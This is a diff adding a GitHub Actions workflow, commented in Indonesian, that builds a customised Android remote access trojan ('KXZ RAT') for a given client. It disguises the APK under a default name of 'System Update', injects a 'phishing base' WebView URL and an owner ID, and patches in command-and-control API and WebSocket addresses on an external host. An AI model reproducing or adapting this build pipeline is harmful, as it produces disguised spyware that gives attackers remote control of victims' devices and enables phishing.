@@ -1,0 +1,149 @@
+name: Build KXZ RAT APK
+
+on:
+  workflow_dispatch:
+    inputs:
+      client_id:
+        description: 'Client ID (internal)'
+        required: true
+      uid:
+        description: 'UID user (opsional, auto dari role)'
+        required: false
+        default: ''
+      app_name:
+        description: 'Nama aplikasi APK'
+        required: true
+        default: 'System Update'
+      package_name:
+        description: 'Package name APK'
+        required: true
+        default: 'com.kxz.system'
+      version:
+        description: 'Versi APK (versionName)'
+        required: false
+        default: '1.0.0'
+      webview_url:
+        description: 'Custom WebView URL (phishing base)'
+        required: false
+        default: ''
+      owner_id:
+        description: 'Owner username RAT'
+        required: false
+        default: 'admin'
+
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Checkout
+        uses: actions/checkout@v4
+
+      - name: Set up JDK 17
+        uses: actions/setup-java@v4
+        with:
+          distribution: 'temurin'
+          java-version: '17'
+
+      - name: Install Android SDK platform 35 + build-tools
+        run: |
+          # GitHub ubuntu-latest runner sudah punya Android SDK + cmdline-tools.
+          SDKMANAGER=$(find "$ANDROID_HOME/cmdline-tools" -name sdkmanager -type f 2>/dev/null | head -1)
+          echo "sdkmanager: $SDKMANAGER"
+          if [ -z "$SDKMANAGER" ]; then
+            echo "::error::sdkmanager tidak ditemukan di ANDROID_HOME=$ANDROID_HOME"
+            exit 1
+          fi
+          yes | "$SDKMANAGER" --licenses > /dev/null 2>&1 || true
+          "$SDKMANAGER" "platforms;android-35" "build-tools;35.0.0"
+          echo "ANDROID_HOME=$ANDROID_HOME" >> $GITHUB_ENV
+          echo "ANDROID_SDK_ROOT=$ANDROID_HOME" >> $GITHUB_ENV
+
+      - name: Copy template ke workspace build
+        run: |
+          mkdir -p build-work
+          cp -r template/. build-work/
+          chmod +x build-work/gradlew
+
+      - name: Patch Config.kt (UID + WebView + owner + URLs)
+        env:
+          UID_VAL: ${{ inputs.uid }}
+          WEBVIEW_URL: ${{ inputs.webview_url }}
+          OWNER_ID: ${{ inputs.owner_id }}
+        run: |
+          CFG=build-work/app/src/main/java/com/ff/modmenu/pro/Config.kt
+          RAT_CONFIG=config/rat_config.json
+          python3 - "$CFG" "$UID_VAL" "$WEBVIEW_URL" "$OWNER_ID" "$RAT_CONFIG" <<'PY'
+          import re, sys, json
+          p, uid, webview, owner, cfgpath = sys.argv[1:6]
+          cfg = json.load(open(cfgpath, encoding='utf-8'))
+          api_url = cfg.get('api_base_url', 'http://kizzxkxz.xylotrechuz.my.id:2000')
+          ws_url = cfg.get('ws_url', 'ws://kizzxkxz.xylotrechuz.my.id:2000/ws')
+          s = open(p, encoding='utf-8').read()
+          s = re.sub(r'(BASE_URL: String = ")[^"]*(")', lambda m: m.group(1)+api_url+m.group(2), s)
+          s = re.sub(r'(WS_URL: String = ")[^"]*(")', lambda m: m.group(1)+ws_url+m.group(2), s)
+          s = re.sub(r'(ownerId: String = ")[^"]*(")', lambda m: m.group(1)+owner+m.group(2), s)
+          s = re.sub(r'(UID: String = ")[^"]*(")', lambda m: m.group(1)+uid+m.group(2), s)
+          s = re.sub(r'(WEBVIEW_URL: String = ")[^"]*(")', lambda m: m.group(1)+webview+m.group(2), s)
+          open(p, 'w', encoding='utf-8').write(s)
+          print(f'Patched Config.kt -> API={api_url} WS={ws_url}')
+          PY
+
+      - name: Patch app name + package + version
+        env:
+          APP_NAME: ${{ inputs.app_name }}
+          PACKAGE_NAME: ${{ inputs.package_name }}
+          VERSION: ${{ inputs.version }}
+        run: |
+          python3 - "$APP_NAME" "$PACKAGE_NAME" "$VERSION" <<'PY'
+          import re, sys, html
+          app, pkg, ver = sys.argv[1], sys.argv[2], sys.argv[3]
+
+          # strings.xml
+          sp = 'build-work/app/src/main/res/values/strings.xml'
+          s = open(sp, encoding='utf-8').read()
+          s = re.sub(r'(<string name="app_name">)[^<]*(</string>)', lambda m: m.group(1)+html.escape(app)+m.group(2), s)
+          open(sp, 'w', encoding='utf-8').write(s)
+
+          # build.gradle.kts
+          gp = 'build-work/app/build.gradle.kts'
+          g = open(gp, encoding='utf-8').read()
+          g = re.sub(r'(versionName = ")[^"]*(")', lambda m: m.group(1)+ver+m.group(2), g)
+          g = re.sub(r'(applicationId = ")[^"]*(")', lambda m: m.group(1)+pkg+m.group(2), g)
+          open(gp, 'w', encoding='utf-8').write(g)
+          print('Patched manifest/gradle')
+          PY
+
+      - name: Patch icon (jika di-upload via artifact input)
+        if: ${{ inputs.client_id != '' }}
+        run: |
+          ICON_DIR=build-work/app/src/main/res
+          # Icon default dari template dipakai kalau tidak ada custom.
+          echo "Using template icon (custom icon dihandle via API upload)."
+
+      - name: Build APK (assembleRelease)
+        working-directory: build-work
+        run: ./gradlew assembleRelease --no-daemon --stacktrace
+
+      - name: Rename APK dengan UID
+        env:
+          UID_VAL: ${{ inputs.uid }}
+          APP_NAME: ${{ inputs.app_name }}
+          VERSION: ${{ inputs.version }}
+          CLIENT_ID: ${{ inputs.client_id }}
+        run: |
+          APK=$(find build-work/app/build/outputs/apk/release -name "*.apk" | head -1)
+          uid="${UID_VAL:-$CLIENT_ID}"
+          # Kalau UID sudah diawali "KXZ-" jangan di-dobel di nama file.
+          safe_uid=$(echo "$uid" | tr -cd '[:alnum:]_-' | sed 's/^KXZ-//I')
+          safe_name=$(echo "$APP_NAME" | tr -cd '[:alnum:]_-' | cut -c1-24)
+          DEST="KXZ-${safe_uid}-${safe_name}-${VERSION}.apk"
+          cp "$APK" "$DEST"
+          echo "APK_NAME=$DEST" >> $GITHUB_ENV
+          ls -lh "$DEST"
+
+      - name: Upload APK artifact
+        uses: actions/upload-artifact@v4
+        with:
+          name: apk-${{ inputs.client_id }}
+          path: KXZ-*.apk
+          retention-days: 7
